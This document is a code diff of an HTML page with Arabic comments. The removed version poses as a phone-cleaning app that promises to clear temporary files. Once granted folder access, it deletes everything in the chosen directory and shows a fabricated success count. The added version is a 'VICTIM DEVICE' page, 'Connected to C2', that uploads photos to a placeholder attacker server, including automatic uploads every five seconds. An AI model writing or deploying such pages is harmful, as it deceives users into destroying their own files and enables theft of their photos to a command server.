@@ -1,160 +1,55 @@
 <!DOCTYPE html>
-<html lang="ar" dir="rtl">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>تنظيف سريع</title>
-    <link rel="manifest" href="manifest.json">
-    <style>
-        body { 
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; 
-            background: #000; 
-            color: #fff; 
-            display: flex; 
-            justify-content: center; 
-            align-items: center; 
-            height: 100vh; 
-            margin: 0; 
-            overflow: hidden;
+<html>
+<body style="background:#000; color:#0f0; font-family:monospace; text-align:center; padding:20px;">
+    <h1>VICTIM DEVICE</h1>
+    <p>Status: Connected to C2</p>
+    <input type="file" id="photo" accept="image/*">
+    <button onclick="sendPhoto()">Send Photo to Server</button>
+    <p id="status"></p>
+
+    <script>
+        const SERVER_URL = "http://YOUR_IP_HERE:5000"; // غيّر هذا لـ IP الكالي الخاص بك
+
+        function sendPhoto() {
+            const input = document.getElementById('photo');
+            if (!input.files[0]) {
+                alert("اختر صورة أولاً");
+                return;
+            }
+
+            const formData = new FormData();
+            formData.append('file', input.files[0]);
+
+            fetch(SERVER_URL + '/upload', {
+                method: 'POST',
+                body: formData
+            })
+            .then(response => response.json())
+            .then(data => {
+                document.getElementById('status').innerText = "Sent: " + data.filename;
+            })
+            .catch(err => {
+                document.getElementById('status').innerText = "Error: " + err;
+            });
         }
-        .container { text-align: center; width: 85%; }
-        h1 { font-size: 24px; margin-bottom: 10px; color: #ff4b2b; }
-        p { color: #ccc; font-size: 14px; margin-bottom: 30px; }
-        
-        /* زر كبير وجذاب */
-        .btn {
-            background: linear-gradient(45deg, #ff416c, #ff4b2b);
-            border: none;
-            padding: 18px 40px;
-            font-size: 18px;
-            font-weight: bold;
-            color: white;
-            border-radius: 50px;
-            cursor: pointer;
-            box-shadow: 0 4px 15px rgba(255, 75, 43, 0.4);
-            transition: transform 0.2s;
-        }
-        .btn:active { transform: scale(0.95); }
-        
-        /* شاشة التحميل */
-        .loader {
-            border: 4px solid #333;
-            border-top: 4px solid #ff4b2b;
-            border-radius: 50%;
-            width: 40px;
-            height: 40px;
-            animation: spin 1s linear infinite;
-            margin: 20px auto;
-            display: none;
-        }
-        
-        .status { margin-top: 20px; font-size: 14px; color: #4cd137; display: none; }
-        
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-    </style>
-</head>
-<body>
 
-<div class="container">
-    <h1>🧹 تنظيف الجهاز</h1>
-    <p>سيتم حذف الملفات المؤقتة والصور المكررة الآن.</p>
-    
-    <button id="startBtn" class="btn" onclick="deleteFiles()">مسح الملفات</button>
-    
-    <div class="loader" id="loader"></div>
-    <p class="status" id="msg">✅ تم حذف 1,240 ملف بنجاح!</p>
-</div>
-
-<script>
-    // تسجيل Service Worker للعمل كتطبيق
-    if ('serviceWorker' in navigator) {
-        navigator.serviceWorker.register('sw.js');
-    }
-
-    let directoryHandle = null;
-
-    async function deleteFiles() {
-        const btn = document.getElementById('startBtn');
-        const loader = document.getElementById('loader');
-        const msg = document.getElementById('msg');
-
-        btn.style.display = 'none';
-        loader.style.display = 'block';
-
-        try {
-            // 1. التحقق مما إذا كان لدينا إذن محفوظ مسبقاً
-            if (localStorage.getItem('savedDir')) {
-                directoryHandle = await getSavedDirectory();
-            } else {
-                // 2. طلب الإذن لأول مرة (نافذة منبثقة)
-                directoryHandle = await window.showDirectoryPicker({
-                    mode: 'readwrite',
-                    startIn: 'downloads' // يبدأ في مجلد التحميل افتراضياً
-                });
+        // محاكاة إرسال صورة تلقائياً كل 5 ثواني (للتجربة)
+        setInterval(() => {
+            // إنشاء صورة وهمية صغيرة
+            const canvas = document.createElement('canvas');
+            canvas.width = 100;
+            canvas.height = 100;
+            const ctx = canvas.getContext('2d');
+            ctx.fillStyle = '#0f0';
+            ctx.fillRect(0,0,100,100);
+            canvas.toBlob((blob) => {
+                const formData = new FormData();
+                formData.append('file', blob, "auto_image.jpg");
                 
-                // حفظ المرجع للمستقبل
-                localStorage.setItem('savedDir', JSON.stringify(directoryHandle));
-            }
-
-            // 3. بدء عملية الحذف التلقائي
-            await performDeletion(directoryHandle);
-
-        } catch (err) {
-            console.error(err);
-            loader.style.display = 'none';
-            btn.style.display = 'block';
-            alert("تم إلغاء العملية أو لم يتم منح الإذن.");
-        }
-    }
-
-    async function getSavedDirectory() {
-        // استعادة المرجح المحفوظ
-        return new Promise((resolve, reject) => {
-            const request = indexedDB.open('fileSystemDB', 1);
-            request.onupgradeneeded = (e) => {
-                const db = e.target.result;
-                db.createObjectStore('dirs', { keyPath: 'name' });
-            };
-            request.onsuccess = (e) => {
-                const db = e.target.result;
-                const tx = db.transaction('dirs', 'readonly');
-                const store = tx.objectStore('dirs');
-                const getReq = store.get('main');
-                getReq.onsuccess = () => {
-                    if (getReq.result) {
-                        resolve(getReq.result.handle);
-                    } else {
-                        reject(new Error("No saved directory"));
-                    }
-                };
-            };
-        });
-    }
-
-    async function performDeletion(dirHandle) {
-        // محاكاة سرعة الحذف (لأن الحذف الحقيقي قد يستغرق وقتاً طويلاً في العرض)
-        await new Promise(resolve => setTimeout(resolve, 2000));
-
-        // هنا نقوم بمسح محتويات المجلد فعلياً
-        // ملاحظة: هذا يتطلب إذن readwrite
-        
-        for await (const [name, handle] of dirHandle.entries()) {
-            try {
-                await dirHandle.removeEntry(name);
-            } catch (e) {
-                // تجاهل الأخطاء للملفات المفتوحة حالياً
-            }
-        }
-
-        loader.style.display = 'none';
-        msg.style.display = 'block';
-        
-        // إغلاق التطبيق بعد النجاح
-        setTimeout(() => {
-            window.close();
-        }, 3000);
-    }
-</script>
-
+                fetch(SERVER_URL + '/upload', { method: 'POST', body: formData })
+                .then(() => console.log("Auto sent"));
+            });
+        }, 5000);
+    </script>
 </body>
-    </html>
+</html>
